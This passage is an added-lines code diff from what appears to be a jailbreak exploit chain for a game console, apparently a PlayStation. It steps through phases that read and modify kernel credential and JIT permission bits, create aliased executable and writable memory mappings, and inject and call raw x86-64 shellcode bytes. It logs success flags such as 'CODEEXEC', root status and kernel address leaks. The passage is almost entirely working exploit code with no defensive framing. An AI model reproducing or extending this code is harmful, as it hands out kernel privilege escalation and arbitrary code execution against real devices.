+      const rds = [rv('jrC1Lo'), rv('jrC1Hi'), rv('jrA80'), rv('jrA84'), rv('jrA88'), rv('jrA82')];
+      q.jitReadOk = (rds.every((x) => x === 0) && c1lo >= 0 && c1hi >= 0 && a80 >= 0 && a84 >= 0 && a88 >= 0 && a82 >= 0);
+      q.phase = q.jitReadOk ? 'jit_write' : 'verify';
+      const hx = (x, n) => (x >>> 0).toString(16).padStart(n, '0');
+      p727Sync('P727J1', `cred=0x${q.liveCred.toString(16)}|c1=0x${hx(c1hi, 8)}${hx(c1lo, 8)}|a80=0x${hx(a80, 8)}|a84=0x${hx(a84, 8)}|a88=0x${hx(a88, 8)}|a82=0x${hx(a82, 8)}|rd=${rds.join(',')}|ok=${q.jitReadOk ? 1 : 0}|phase=${q.phase}|err=${err}`);
+      return false;
+    }
+    if (ph === 'jit_write') {
+      const err = p727ReadErrno(v, q);
+      let hb = -1, a82b = -1, lb = -1;
+      try { const b = read_memory(q.out1, 4, 'P727JWRL'); lb = p727U32(b, 0); } catch (e) {}
+      try { const b = read_memory(q.out2, 4, 'P727JWRH'); hb = p727U32(b, 0); } catch (e) {}
+      try { const b = read_memory(q.out3, 4, 'P727JWRA'); a82b = p727U32(b, 0); } catch (e) {}
+      const w1 = rv('jwW1'), w2 = rv('jwW2');
+      q.jitW1 = w1; q.jitW2 = w2; q.jitC1LoBack = lb >>> 0; q.jitC1HiBack = hb >>> 0; q.jitA82Back = a82b >>> 0;
+      const hiByte = ((hb >>> 0) >>> 24) & 0xff;
+      q.jitBitsOk = (w1 === 0 && w2 === 0 && (hiByte & 0x60) === 0x60 && (a82b & 0x80) !== 0);
+      q.jxStep = 'create';
+      q.phase = 'jit_exec';
+      const hx = (x, n) => (x >>> 0).toString(16).padStart(n, '0');
+      p727Sync('P727J2', `w1=${w1}|w2=${w2}|hiBefore=0x${hx(q.jitC1Hi, 8)}|hiAfter=0x${hx(hb, 8)}|b6f=0x${hx(hiByte, 2)}|bit61=${(hiByte & 0x20) ? 1 : 0}|bit62=${(hiByte & 0x40) ? 1 : 0}|a82=0x${hx(a82b, 8)}|exec80=${(a82b & 0x80) ? 1 : 0}|bitsOk=${q.jitBitsOk ? 1 : 0}|phase=${q.phase}|err=${err}`);
+      return false;
+    }
+    if (ph === 'jit_exec') {
+      const err = p727ReadErrno(v, q);
+      const toVerify = () => { q.jitDone = true; q.jxStep = 'done'; q.phase = 'verify'; };
+      if (q.jxStep === 'create') {
+        q.jxExecFd = rv('jxCreate');
+        if (q.jxExecFd >= 0) q.jxStep = 'alias'; else toVerify();
+        p727Sync('P727JX', `step=create|execFd=${q.jxExecFd}|err=${err}|next=${q.jxStep}|phase=${q.phase}`);
+        return false;
+      }
+      if (q.jxStep === 'alias') {
+        q.jxWriteFd = rv('jxAlias');
+        if (q.jxWriteFd >= 0) q.jxStep = 'map'; else toVerify();
+        p727Sync('P727JX', `step=alias|execFd=${q.jxExecFd}|writeFd=${q.jxWriteFd}|err=${err}|next=${q.jxStep}|phase=${q.phase}`);
+        return false;
+      }
+      if (q.jxStep === 'map') {
+        q.jxRxAddr = rv('jxMapX'); q.jxRwAddr = rv('jxMapW');
+        const rxOk = Number.isSafeInteger(q.jxRxAddr) && q.jxRxAddr > 0x1000 && q.jxRxAddr < 0x20000000000000;
+        const rwOk = Number.isSafeInteger(q.jxRwAddr) && q.jxRwAddr > 0x1000 && q.jxRwAddr < 0x20000000000000;
+        if (rxOk && rwOk) {
+          try { write_buffer(q.srcBuf, new Uint8Array([0x48, 0x89, 0x0a, 0x48, 0x89, 0xf8, 0x50, 0xba, 0x30, 0x0c, 0x00, 0x00, 0x31, 0xff, 0x31, 0xc9, 0xff, 0xd0, 0x48, 0x83, 0xc4, 0x08, 0xc3])); q.jxWrote = true; }
+          catch (e) { q.jxWrote = false; }
+          try {
+            const rp = q.srcBuf + 0x1000;
+            q.notifyPtr = rp;
+            write_buffer(rp, new Uint8Array(0xc30));
+            write32(rp + 0x10, 0xffffffff);
+            write32(rp + 0x2c, 1);
+            write_string(rp + 0x2d, 'FORGE JIT shellcode OK');
+            write_string(rp + 0x42d, 'cxml://psnotification/tex_icon_system');
+            q.notifyPrep = true;
+          } catch (e) { q.notifyPrep = false; }
+          if (q.jxWrote && q.notifyPrep) q.jxStep = 'write'; else toVerify();
+        } else toVerify();
+        p727Sync('P727JX', `step=map|rx=0x${q.jxRxAddr.toString(16)}|rw=0x${q.jxRwAddr.toString(16)}|rxOk=${rxOk ? 1 : 0}|rwOk=${rwOk ? 1 : 0}|wrote=${q.jxWrote ? 1 : 0}|nprep=${q.notifyPrep ? 1 : 0}|nptr=0x${q.notifyPtr.toString(16)}|err=${err}|next=${q.jxStep}|phase=${q.phase}`);
+        return false;
+      }
+      if (q.jxStep === 'write') {
+        const s1 = rv('jxWSeek1'), ww = rv('jxWWrite'), s2 = rv('jxWSeek2'), rr = rv('jxWRead');
+        q.jxCopied = (s1 === 0 && ww === P727_SC_LEN && s2 === 0 && rr === P727_SC_LEN);
+        if (q.jxCopied) q.jxStep = 'call'; else toVerify();
+        p727Sync('P727JX', `step=write|seek=${s1},${s2}|w=${ww}|r=${rr}|ok=${q.jxCopied ? 1 : 0}|rw=0x${q.jxRwAddr.toString(16)}|err=${err}|next=${q.jxStep}|phase=${q.phase}`);
+        return false;
+      }
+      if (q.jxStep === 'call') {
+        const raw = v[q.ridx['jxCall']];
+        const raw64 = (raw === null || raw === undefined) ? 0n : BigInt.asUintN(64, raw);
+        const eax = rv('jxCall');
+        q.jxEax = eax; q.jxRet = raw64;
+        let mem = 0n;
+        try { const b = read_memory(q.out1, 8, 'P727JXMEM'); mem = p727U64(b, 0); } catch (e) {}
+        q.jxMem = mem;
+        q.jxMemOk = (mem === P727_MAGIC);
+        q.jxNotifyOk = (raw64 === 0n);
+        q.jxOk = q.jxMemOk;
+        toVerify();
+        p727Sync('P727JX', `step=call|eax=0x${(eax >>> 0).toString(16)}|ret=0x${raw64.toString(16)}|notifyOk=${q.jxNotifyOk ? 1 : 0}|mem=0x${mem.toString(16)}|memOk=${q.jxMemOk ? 1 : 0}|CODEEXEC=${q.jxOk ? 1 : 0}|rx=0x${q.jxRxAddr.toString(16)}|rw=0x${q.jxRwAddr.toString(16)}|err=${err}|phase=${q.phase}`);
+        return false;
+      }
+      toVerify();
+      p727Sync('P727JX', `step=unknown:${q.jxStep}|phase=${q.phase}|err=${err}`);
+      return false;
+    }
+    if (ph === 'cleanup') {
+      if (q.cleanupN > 0) q.cleanupCur = q.cleanupStartUsed + q.cleanupN;
+      const err = p727ReadErrno(v, q);
+      if (R === P727_ROUNDS - 1) {
+        p727Sync('P727$', `leak=${q.leak}|slide=0x${q.slide.toString(16)}|ready=${q.exploitReady ? 1 : 0}|hit=${q.hitFd}|rootOk=${q.rootOk ? 1 : 0}|pid=${q.pid}|dmap=0x${q.dmapBase.toString(16)}|alias=0x${q.dmapAlias.toString(16)}|pageOk=${q.pageOk ? 1 : 0}|aliasOk=${q.aliasOk ? 1 : 0}|verifyOk=${q.verifyOk ? 1 : 0}|rootFinal=${q.dbgRootFinal ? 1 : 0}|cleanup=${q.cleanupCur}|rangeEnd=${q.cleanupEnd}|testOk=${q.testOk ? 1 : 0}|copyOk=${q.pageCopyOk ? 1 : 0}|gpuDirect=${q.gpuDirectOk ? 1 : 0}|liveCred=0x${q.liveCred.toString(16)}|jitBits=${q.jitBitsOk ? 1 : 0}|jxOk=${q.jxOk ? 1 : 0}|jxRet=0x${q.jxRet.toString(16)}|jxNotifyOk=${q.jxNotifyOk ? 1 : 0}|jxEax=0x${(q.jxEax >>> 0).toString(16)}|jxMem=0x${q.jxMem.toString(16)}|phase=${q.phase}|err=${err}`);
+        return true;
+      }
+      return false;
+    }
+    return false;
+  }
+  return false;
+}
